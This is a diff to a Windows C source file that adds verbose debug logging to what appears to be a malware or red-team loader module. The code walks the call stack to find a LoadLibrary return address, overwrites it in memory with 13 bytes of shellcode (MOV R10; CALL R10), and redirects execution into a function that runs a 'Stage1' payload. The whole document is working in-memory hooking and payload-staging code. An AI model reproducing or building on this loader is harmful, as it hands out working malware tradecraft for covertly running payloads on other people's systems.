@@ -18,14 +18,22 @@ typedef struct {
 
 static BOOL GetDbgHelpFunctionPointers(DbgHelpFunctions* out) {
     if (!out) return FALSE;
+    DebugLog("[CFR]   Loading dbghelp.dll...");
     HMODULE hDbg = LoadLibraryA("dbghelp.dll");
-    if (!hDbg) return FALSE;
+    if (!hDbg) {
+        DebugLog("[CFR]   FAILED: LoadLibrary(dbghelp.dll)");
+        return FALSE;
+    }
     out->pSymFunctionTableAccess64 = (PSYM_FUNCTION_TABLE_ACCESS64)GetProcAddress(hDbg, "SymFunctionTableAccess64");
     out->pSymGetModuleBase64       = (PSYM_GET_MODULE_BASE64)GetProcAddress(hDbg, "SymGetModuleBase64");
+    DebugLog("[CFR]   dbghelp.dll loaded, function pointers resolved");
     return (out->pSymFunctionTableAccess64 && out->pSymGetModuleBase64);
 }
 
 UINT_PTR GetLoadLibraryReturnAddress() {
+    DebugLog("[CFR] --- GetLoadLibraryReturnAddress ---");
+    DebugLog("[CFR]   Walking call stack to find LoadLibrary frame...");
+
     UINT_PTR result = 0;
     DbgHelpFunctions funcs;
     LPCSTR szLoadLibrary = "LoadLibrary";
@@ -39,8 +47,13 @@ UINT_PTR GetLoadLibraryReturnAddress() {
     CONTEXT context = { 0 };
     context.ContextFlags = CONTEXT_FULL;
     RtlCaptureContext(&context);
+    DebugLog("[CFR]   RtlCaptureContext OK");
 
-    if (!SymInitialize(hProcess, NULL, TRUE)) return 0;
+    if (!SymInitialize(hProcess, NULL, TRUE)) {
+        DebugLog("[CFR]   FAILED: SymInitialize");
+        return 0;
+    }
+    DebugLog("[CFR]   SymInitialize OK — symbols loaded");
 
     STACKFRAME64 sf = { 0 };
     sf.AddrPC.Offset    = context.Rip;    sf.AddrPC.Mode    = AddrModeFlat;
@@ -48,6 +61,7 @@ UINT_PTR GetLoadLibraryReturnAddress() {
     sf.AddrStack.Offset = context.Rsp;    sf.AddrStack.Mode = AddrModeFlat;
 
     BOOL fLoadLibrary = FALSE;
+    int frameIdx = 0;
 
     while (TRUE) {
         BOOL ok = StackWalk64(IMAGE_FILE_MACHINE_AMD64, hProcess, hThread, &sf, &context,
@@ -64,6 +78,15 @@ UINT_PTR GetLoadLibraryReturnAddress() {
         if (SymFromAddr(hProcess, sf.AddrPC.Offset, &disp, pSym))
             name = pSym->Name;
 
+        CHAR frameMsg[256];
+        _snprintf_s(frameMsg, sizeof(frameMsg), _TRUNCATE,
+            "[CFR]   Frame[%d]: %s (PC=0x%llX, Ret=0x%llX)",
+            frameIdx, name,
+            (unsigned long long)sf.AddrPC.Offset,
+            (unsigned long long)sf.AddrReturn.Offset);
+        DebugLog(frameMsg);
+        frameIdx++;
+
         if (!strncmp(szLoadLibrary, name, sizeof(szLoadLibrary)))
             fLoadLibrary = TRUE;
         if (!ok) { if (fLoadLibrary) break; }
@@ -72,16 +95,29 @@ UINT_PTR GetLoadLibraryReturnAddress() {
         for (int i = 0; i < 4; i++) {
             if (strcmp(name, szLoadLibraries[i]) == 0) {
                 result = sf.AddrReturn.Offset;
+                CHAR foundMsg[256];
+                _snprintf_s(foundMsg, sizeof(foundMsg), _TRUNCATE,
+                    "[CFR]   >>> FOUND %s, return address = 0x%llX",
+                    name, (unsigned long long)result);
+                DebugLog(foundMsg);
                 break;
             }
         }
     }
 
     SymCleanup(hProcess);
+    if (!result) DebugLog("[CFR]   LoadLibrary frame NOT found in call stack");
+    DebugLog("[CFR] --- GetLoadLibraryReturnAddress DONE ---");
     return result;
 }
 
 LPVOID SaveOriginalBytes(LPCVOID lpAddr, SIZE_T cbSize) {
+    CHAR msg[128];
+    _snprintf_s(msg, sizeof(msg), _TRUNCATE,
+        "[CFR] SaveOriginalBytes: %zu bytes at 0x%llX",
+        cbSize, (unsigned long long)(UINT_PTR)lpAddr);
+    DebugLog(msg);
+
     LPVOID lpFinal = malloc(cbSize);
     LPVOID lpTemp  = malloc(cbSize);
     if (!lpFinal || !lpTemp) { free(lpFinal); free(lpTemp); return NULL; }
@@ -95,26 +131,45 @@ LPVOID SaveOriginalBytes(LPCVOID lpAddr, SIZE_T cbSize) {
     free(lpTemp);
     if (err != 0) { free(lpFinal); return NULL; }
 
+    DebugLog("[CFR] Original bytes saved OK");
     return lpFinal;
 }
 
 LPVOID SearchTargetAddress(LPCVOID lpStart) {
+    DebugLog("[CFR] SearchTargetAddress: scanning for PUSH RAX; PUSH RSI pattern...");
     BYTE buf[32];
     if (memcpy_s(buf, sizeof(buf), lpStart, sizeof(buf)) != 0) return NULL;
 
     UINT_PTR addr = (UINT_PTR)lpStart;
     for (SIZE_T i = 0; i < sizeof(buf); i++) {
         if (buf[i] == 0x50 && i + 1 < sizeof(buf) && buf[i + 1] == 0x56) {
+            CHAR msg[128];
+            _snprintf_s(msg, sizeof(msg), _TRUNCATE,
+                "[CFR] Target found at offset +%zu -> 0x%llX",
+                i, (unsigned long long)addr);
+            DebugLog(msg);
             return (LPVOID)addr;
         }
         addr++;
     }
+    DebugLog("[CFR] Pattern NOT found");
     return NULL;
 }
 
 BOOL HookAtAddress(LPVOID lpPatch, LPVOID pTarget) {
+    CHAR msg[256];
+    _snprintf_s(msg, sizeof(msg), _TRUNCATE,
+        "[CFR] HookAtAddress: patching 0x%llX -> redirect to 0x%llX",
+        (unsigned long long)(UINT_PTR)lpPatch,
+        (unsigned long long)(UINT_PTR)g_pTargetAddress);
+    DebugLog(msg);
+
     DWORD dwOld;
-    if (!VirtualProtect(lpPatch, 13, PAGE_EXECUTE_READWRITE, &dwOld)) return FALSE;
+    DebugLog("[CFR]   VirtualProtect(PAGE_EXECUTE_READWRITE)...");
+    if (!VirtualProtect(lpPatch, 13, PAGE_EXECUTE_READWRITE, &dwOld)) {
+        DebugLog("[CFR]   FAILED: VirtualProtect");
+        return FALSE;
+    }
 
     // MOV R10, <target>; CALL R10
     *(WORD*)((UINT_PTR)lpPatch) = 0xBA49;
@@ -122,14 +177,16 @@ BOOL HookAtAddress(LPVOID lpPatch, LPVOID pTarget) {
     *(BYTE*)((UINT_PTR)lpPatch + 10) = 0x41;
     *(BYTE*)((UINT_PTR)lpPatch + 11) = 0xFF;
     *(BYTE*)((UINT_PTR)lpPatch + 12) = 0xD2;
+    DebugLog("[CFR]   Shellcode written: MOV R10, addr; CALL R10 (13 bytes)");
 
     DWORD dwDummy;
     VirtualProtect(lpPatch, 13, dwOld, &dwDummy);
-    DebugLog("[+] Hooked return address");
+    DebugLog("[CFR]   VirtualProtect restored, hook ACTIVE");
     return TRUE;
 }
 
 BOOL UnhookAtAddress(LPCVOID lpSaved, LPVOID lpPatch, SIZE_T cbSize) {
+    DebugLog("[CFR] UnhookAtAddress: restoring original bytes");
     LPVOID lpTemp = malloc(cbSize);
     if (!lpTemp) return FALSE;
     if (memcpy_s(lpTemp, cbSize, lpSaved, cbSize) != 0) { free(lpTemp); return FALSE; }
@@ -140,13 +197,14 @@ BOOL UnhookAtAddress(LPCVOID lpSaved, LPVOID lpPatch, SIZE_T cbSize) {
     VirtualProtect(lpPatch, cbSize, dwOld, &dwDummy);
     free(lpTemp);
 
+    DebugLog("[CFR] Original bytes restored, hook REMOVED");
     return (err == 0);
 }
 
 extern void ExecuteStage1Payload(void);
 
 VOID MainRedirectTargetFunction() {
-    DebugLog("=== Control flow redirected ===");
+    DebugLog("[CFR] === Control flow REDIRECTED — entering payload ===");
     ExecuteStage1Payload();
 }
 
